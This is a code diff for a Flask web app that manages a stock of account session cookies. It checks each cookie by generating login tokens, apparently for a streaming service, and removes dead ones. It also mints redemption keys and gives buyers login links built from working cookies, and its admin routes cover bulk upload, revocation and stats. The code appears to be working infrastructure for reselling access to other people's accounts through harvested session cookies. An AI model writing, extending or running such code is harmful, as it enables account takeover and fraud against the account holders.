+        return jsonify({"ok": True, "working": False, "links": build_links(tok), "account": _account_for(chosen)})
+
+
+@app.route("/api/admin/stock", methods=["GET"])
+def admin_stock():
+    if not admin_session():
+        return jsonify({"ok": False}), 401
+    out = []
+    for i, c in enumerate(get_stock()):
+        out.append({"id": i, "value": c, "masked": _mask(c)})
+    return jsonify({"ok": True, "stock": out})
+
+
+@app.route("/api/admin/check_cookie", methods=["POST"])
+def check_cookie():
+    if not admin_session():
+        return jsonify({"ok": False, "err": "unauthorized"}), 401
+    d = request.get_json(force=True, silent=True) or {}
+    cookie = d.get("cookie") or d.get("value") or ""
+    if not cookie:
+        return jsonify({"ok": False, "err": "no cookie"}), 400
+    working = gen_nftoken(cookie) is not None
+    if not working:
+        with _lock:
+            stock = get_stock()
+            if cookie in stock:
+                stock.remove(cookie)
+                save_stock(stock)
+    return jsonify({"ok": True, "working": working})
+
+
+@app.route("/api/admin/clear_stock", methods=["POST"])
+def clear_stock():
+    if not admin_session():
+        return jsonify({"ok": False, "err": "unauthorized"}), 401
+    with _lock:
+        ok = save_stock([])
+    if not ok:
+        return jsonify({"ok": False, "err": "storage write failed", "hint": _storage_hint()}), 500
+    log_stat("clear_stock", "")
+    return jsonify({"ok": True, "removed": "all"})
+
+
+@app.route("/api/admin/replace_cookie", methods=["POST"])
+def replace_cookie():
+    if not admin_session():
+        return jsonify({"ok": False, "err": "unauthorized"}), 401
+    d = request.get_json(force=True, silent=True) or {}
+    cookie = d.get("cookie") or d.get("value") or ""
+    with _lock:
+        stock = get_stock()
+        if cookie:
+            try:
+                idx = int(d.get("id"))
+                if 0 <= idx < len(stock) and stock[idx] == cookie:
+                    stock.pop(idx)
+            except Exception:
+                if cookie in stock:
+                    stock.remove(cookie)
+        save_stock(stock)
+        tok = None
+        for c in list(stock):
+            t = gen_nftoken(c)
+            if t:
+                tok = t
+                break
+            else:
+                if c in stock:
+                    stock.remove(c)
+        save_stock(stock)
+    if not tok:
+        return jsonify({"ok": False, "err": "no working cookies left"}), 503
+    return jsonify({"ok": True, "links": build_links(tok)})
+
+
+@app.route("/api/admin/upload", methods=["POST"])
+def upload():
+    if not admin_session():
+        return jsonify({"ok": False, "err": "unauthorized"}), 401
+    d = request.get_json(force=True, silent=True) or {}
+    cookies = parse_stock(d.get("text", ""))
+    if not cookies:
+        return jsonify({"ok": False, "err": "no cookies parsed"}), 400
+    with _lock:
+        stock = get_stock()
+        before = len(stock)
+        for c in cookies:
+            if c not in stock:
+                stock.append(c)
+        ok = save_stock(stock)
+    log_stat("stock_add", len(stock) - before)
+    if not ok:
+        return jsonify({"ok": False, "err": "storage write failed", "hint": _storage_hint()}), 500
+    return jsonify({"ok": True, "added": len(stock) - before, "total": len(stock), "storage": _backend()})
+
+
+@app.route("/api/admin/mint", methods=["POST"])
+def mint():
+    if not admin_session():
+        return jsonify({"ok": False, "err": "unauthorized"}), 401
+    d = request.get_json(force=True, silent=True) or {}
+    try:
+        n = int(d.get("n", 1) or 1)
+    except Exception:
+        n = 1
+    n = max(1, min(n, 500))
+    prefix = (d.get("prefix") or "AK").strip().upper() or "AK"
+    with _lock:
+        meta = get_meta()
         made = []
         for _ in range(n):
-            k = f"{prefix}-{secrets.token_hex(3).upper()[:6]}"
-            meta["keys"][k] = {
-                "key": k,
-                "cookie": None,
-                "pinned_at": None,
-                "redeemed": False,
-                "revoked": False,
-            }
+            k = prefix + "-" + "-".join(secrets.token_hex(2).upper() for _ in range(4))
             made.append(k)
-        save_meta(meta)
-        return _resp(start_response, "200 OK", {"ok": True, "keys": made})
-
-    # ---- Redeem ----
-    if path == "/api/redeem" and method == "POST":
-        body = read_json_body(environ)
-        key = (body.get("key") or "").strip().upper()
-        entry = meta["keys"].get(key)
-        if not entry:
-            return _resp(start_response, "200 OK", {"ok": False, "error": "invalid key"})
-        if entry.get("revoked"):
-            return _resp(start_response, "200 OK", {"ok": False, "error": "key revoked"})
-        cookie, res, changed = pick_cookie_for_key(stock, meta, key)
-        if cookie is None:
-            return _resp(start_response, "200 OK", {"ok": False, "error": "no working cookie available"})
-        entry["redeemed"] = True
-        links = gen_links(_cookie_value(cookie), res.get("profile", ""))
-        save_stock(stock)
-        save_meta(meta)
-        return _resp(start_response, "200 OK", {
-            "ok": True,
-            "key": key,
-            "links": links,
-            "profile": res.get("profile", ""),
-            "country": res.get("country", ""),
-        })
-
-    # ---- Check & Replace / refresh ----
-    if path == "/api/redeem/refresh" and method == "POST":
-        body = read_json_body(environ)
-        key = (body.get("key") or "").strip().upper()
-        entry = meta["keys"].get(key)
-        if not entry:
-            return _resp(start_response, "200 OK", {"ok": False, "error": "invalid key"})
-        if entry.get("revoked"):
-            return _resp(start_response, "200 OK", {"ok": False, "error": "key revoked"})
-        # release current pinned cookie if it's dead, then re-pick
-        if entry.get("cookie"):
-            for c in stock.get("cookies", []):
-                if _cookie_id(c) == entry["cookie"]:
-                    c["pinnedTo"] = None
-                    entry["cookie"] = None
-                    break
-        cookie, res, changed = pick_cookie_for_key(stock, meta, key)
-        if cookie is None:
-            return _resp(start_response, "200 OK", {"ok": False, "error": "no working cookie available"})
-        links = gen_links(_cookie_value(cookie), res.get("profile", ""))
-        save_stock(stock)
-        save_meta(meta)
-        return _resp(start_response, "200 OK", {
-            "ok": True,
-            "key": key,
-            "links": links,
-            "profile": res.get("profile", ""),
-            "country": res.get("country", ""),
-        })
-
-    # ---- Bulk check ----
-    if path == "/api/admin/bulk_check" and method == "POST":
-        body = read_json_body(environ)
-        raw = (body.get("keys") or "")
-        keys = [k.strip().upper() for k in re.split(r"[\s,;]+", raw) if k.strip()]
-        keys = list(dict.fromkeys(keys))[:1000]
-        results = {}
-        counts = {"redeemed": 0, "unredeemed": 0, "revoked": 0, "not_working": 0, "invalid": 0}
-        for k in keys:
-            e = meta["keys"].get(k)
-            if not e:
-                results[k] = "invalid"
-                counts["invalid"] += 1
-                continue
-            if e.get("revoked"):
-                results[k] = "revoked"
-                counts["revoked"] += 1
-                continue
-            if not e.get("redeemed") and not e.get("cookie"):
-                results[k] = "unredeemed"
-                counts["unredeemed"] += 1
-                continue
-            if e.get("cookie"):
-                cookie = next((c for c in stock["cookies"] if _cookie_id(c) == e["cookie"]), None)
-                if cookie:
-                    res = check_cookie_works(_cookie_value(cookie))
-                    if res.get("ok"):
-                        results[k] = "redeemed"
-                        counts["redeemed"] += 1
-                    else:
-                        results[k] = "not_working"
-                        counts["not_working"] += 1
-                    continue
-            results[k] = "not_working"
-            counts["not_working"] += 1
-        return _resp(start_response, "200 OK", {"ok": True, "results": results, "counts": counts})
-
-    # ---- Customer session restore ----
-    if path == "/api/admin/customer_session" and method == "POST":
-        body = read_json_body(environ)
-        key = (body.get("key") or "").strip().upper()
-        entry = meta["keys"].get(key)
-        if not entry:
-            return _resp(start_response, "200 OK", {"ok": False, "error": "invalid key"})
-        if entry.get("revoked"):
-            return _resp(start_response, "200 OK", {"ok": False, "error": "key revoked"})
-        links = []
-        profile = ""
-        country = ""
-        if entry.get("cookie"):
-            cookie = next((c for c in stock["cookies"] if _cookie_id(c) == entry["cookie"]), None)
-            if cookie:
-                links = gen_links(_cookie_value(cookie), "")
-        return _resp(start_response, "200 OK", {
-            "ok": True, "key": key, "links": links, "profile": profile, "country": country
-        })
-
-    # ---- Admin status ----
-    if path == "/api/admin/status":
-        return _resp(start_response, "200 OK", {
-            "ok": True,
-            "cookies": len(stock["cookies"]),
-            "keys": len(meta["keys"]),
-        })
-
-    return _resp(start_response, "404 Not Found", {"ok": False, "error": "not found"})
+        for k in made:
+            meta["keys"].append({"key": k, "made": int(time.time())})
+        ok = save_meta(meta)
+    log_stat("mint", n)
+    if not ok:
+        return jsonify({"ok": False, "err": "storage write failed", "hint": _storage_hint()}), 500
+    return jsonify({"ok": True, "keys": made, "storage": _backend()})
 
 
-# ---------------------------------------------------------------------------
-# handler for local/Vercel-compat
-# ---------------------------------------------------------------------------
-def handler(event=None, context=None):
-    return None
+@app.route("/api/admin/keys", methods=["GET"])
+def admin_keys():
+    if not admin_session():
+        return jsonify({"ok": False}), 401
+    meta = get_meta()
+    pins = meta.get("pins", {})
+    revoked = meta.get("revoked", [])
+    out = []
+    for k in meta.get("keys", []):
+        if not isinstance(k, dict):
+            continue
+        out.append({"key": k.get("key"), "made": k.get("made"), "revoked": k.get("key") in revoked, "pinned": k.get("key") in pins})
+    return jsonify({"ok": True, "keys": out})
+
+
+@app.route("/api/admin/revoke", methods=["POST"])
+def revoke():
+    if not admin_session():
+        return jsonify({"ok": False, "err": "unauthorized"}), 401
+    d = request.get_json(force=True, silent=True) or {}
+    key = (d.get("key") or "").strip()
+    with _lock:
+        meta = get_meta()
+        if key not in [k.get("key") for k in meta.get("keys", []) if isinstance(k, dict)]:
+            return jsonify({"ok": False, "err": "not found"}), 404
+        if key not in meta.get("revoked", []):
+            meta["revoked"].append(key)
+        meta.get("pins", {}).pop(key, None)
+        ok = save_meta(meta)
+    log_stat("revoke", key)
+    if not ok:
+        return jsonify({"ok": False, "err": "storage write failed", "hint": _storage_hint()}), 500
+    return jsonify({"ok": True})
+
+
+@app.route("/api/admin/stats", methods=["GET"])
+def stats():
+    if not admin_session():
+        return jsonify({"ok": False}), 401
+    meta = get_meta()
+    b = _backend()
+    return jsonify({"ok": True, "stock": len(get_stock()), "keys_total": len(meta.get("keys", [])), "keys_revoked": len(meta.get("revoked", [])), "keys_pinned": len(meta.get("pins", {})), "redeems": meta.get("redeems", 0), "site": SITE_NAME, "storage": b, "persistent": b in ("kv", "github")})
+
+
+@app.route("/api/admin/check", methods=["GET"])
+def check():
+    return jsonify({"ok": admin_session()})
+
+
+@app.route("/api/health", methods=["GET"])
+def health():
+    b = _backend()
+    return jsonify({"ok": True, "storage": b, "persistent": b in ("kv", "github"), "gh_repo": GH_REPO, "gh_branch": GH_BRANCH, "gh_token_set": bool(GH_TOKEN), "kv_configured": bool(KV_URL and KV_TOKEN)})
+
+
+def _storage_hint():
+    b = _backend()
+    if b == "tmp":
+        return "No persistent backend configured. Set GITHUB_TOKEN (or KV_REST_API_URL/KV_REST_API_TOKEN) in Vercel → Settings → Environment Variables, then redeploy."
+    if b == "github":
+        return "GitHub storage is configured but the write failed. Check that the token has Contents: Read and Write on the repo, is not expired/revoked, and that GITHUB_REPO/GITHUB_BRANCH are correct."
+    return "KV storage is configured but the write failed. Check KV_REST_API_URL and KV_REST_API_TOKEN."
+
+
+@app.route("/api/purge", methods=["POST"])
+def purge():
+    if not admin_session():
+        return jsonify({"ok": False}), 401
+    with _lock:
+        stock = get_stock()
+        keep = []
+        dead = 0
+        for c in stock:
+            if gen_nftoken(c):
+                keep.append(c)
+            else:
+                dead += 1
+        save_stock(keep)
+    log_stat("purge", dead)
+    return jsonify({"ok": True, "purged": dead, "remaining": len(keep)})
+
+
+@app.errorhandler(404)
+def not_found(e):
+    if request.path.startswith("/api/"):
+        return jsonify({"ok": False, "err": "not found"}), 404
+    return _page("index.html")
+
+
+if __name__ == "__main__":
+    app.run(debug=True, port=5000)
